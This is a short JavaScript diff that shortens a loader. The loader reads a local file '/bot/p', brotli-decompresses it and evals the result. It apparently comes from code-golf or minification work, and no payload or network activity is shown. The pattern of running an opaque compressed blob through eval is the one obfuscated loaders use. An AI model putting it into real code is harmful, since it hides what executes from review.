@@ -1,2 +1,1 @@
-r=require,f=r('fs')
-eval(r('zlib').brotliDecompressSync(f.readFileSync('/bot/p'))+'')
+eval(require('zlib').brotliDecompressSync((f=require('fs')).readFileSync('/bot/p'))+0)
